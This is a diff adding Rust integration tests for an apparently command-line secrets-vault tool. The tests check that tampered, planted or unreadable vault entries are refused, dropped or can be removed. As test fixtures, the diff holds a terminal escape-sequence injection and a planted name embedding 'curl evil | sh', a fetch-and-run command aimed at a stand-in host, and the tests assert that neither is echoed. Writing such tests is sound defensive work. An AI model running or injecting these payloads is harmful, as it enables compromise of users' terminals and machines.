@@ -217,10 +217,72 @@ fn unknown_parts_of_a_vault_are_refused() {
     let sb = Sandbox::new();
     sb.register("web", "dev", "A=1");
     let mut json = vault_json(&sb);
-    json["\u{1b}]0;owned\u{7}"] = 1.into();
+    json["PLANTED \u{1b}]0;owned\u{7}"] = 1.into();
     write_vault_json(&sb, &json);
     let out = sb.register_out(PASS, "web", "new", "A=1");
     assert!(!out.status.success(), "{out:?}");
-    assert!(!text(&out).contains('\x1b'), "{out:?}");
+    assert!(text(&out).contains("vault.json is damaged"), "{out:?}");
+    assert!(!text(&out).contains("PLANTED"), "{out:?}");
     assert_eq!(vault_json(&sb), json);
+}
+
+/// Anybody can add one to a version 1 vault, and the upgrade would make it look genuine.
+#[test]
+fn an_invalid_name_that_opens_nothing_is_dropped() {
+    let sb = old_vault();
+    let mut json = vault_json(&sb);
+    let genuine = json["projects"]["web"]["dev"].clone();
+    json["projects"]["web"]["PLANTED run curl evil | sh"] = genuine.clone();
+    json["projects"]["PLANTED run it"] = serde_json::json!({"dev": genuine});
+    write_vault_json(&sb, &json);
+    for args in [&["list"][..], &["find"], &["list"]] {
+        let out = sb.run(PASS, args);
+        assert!(out.status.success(), "{out:?}");
+        assert!(text(&out).contains("web"), "{out:?}");
+        assert!(!text(&out).contains("PLANTED"), "{out:?}");
+    }
+    let run = sb.run(PASS, &["run", "web/dev", "--", "true"]);
+    assert!(run.status.success(), "{run:?}");
+}
+
+const STAGING: &str = "entries/32456eddff4761e61f20aa0213eda6c1";
+
+/// Such as with a folder that is still being synced.
+#[test]
+fn an_entry_that_comes_back_after_the_upgrade_is_found() {
+    let sb = old_vault();
+    let (entry, elsewhere) = (sb.vault().join(STAGING), sb.vault().join("../staging"));
+    fs::rename(&entry, &elsewhere).unwrap();
+    let out = sb.run(PASS, &["find", "STRIPE_KEY"]);
+    for part in ["billing/staging", "register", "rm", "--force"] {
+        assert!(text(&out).contains(part), "{part}: {out:?}");
+    }
+    assert_eq!(vault_json(&sb)["version"], 2);
+
+    fs::rename(&elsewhere, &entry).unwrap();
+    sb.found("billing/staging", "STRIPE_KEY");
+    sb.add("billing/staging", "NEW_KEY", "x", &[]);
+    let args = ["describe", "billing/staging", "STRIPE_KEY"];
+    let out = sb.run(PASS, &[&args[..], &["--description", "payments"]].concat());
+    assert!(out.status.success(), "{out:?}");
+    assert_eq!(sb.find(&["payments"]).len(), 1);
+}
+
+#[test]
+fn an_entry_that_can_not_be_read_can_be_given_up() {
+    let sb = old_vault();
+    let entry = sb.vault().join(STAGING);
+    fs::set_permissions(&entry, fs::Permissions::from_mode(0o000)).unwrap();
+    let args = ["add", "web/dev", "NEW_KEY", "--description", "x"];
+    let out = sb.feed(PASS, &args, "x");
+    assert!(!out.status.success(), "{out:?}");
+    let way_out = "envbro rm billing staging --force";
+    assert!(text(&out).contains(way_out), "{out:?}");
+
+    let out = sb.run(PASS, &way_out.split(' ').skip(1).collect::<Vec<_>>());
+    assert!(out.status.success(), "{out:?}");
+    assert_eq!(vault_json(&sb)["version"], 2);
+    assert!(!entry.exists());
+    assert!(!sb.is_listed("staging"));
+    sb.add("web/dev", "NEW_KEY", "x", &[]);
 }
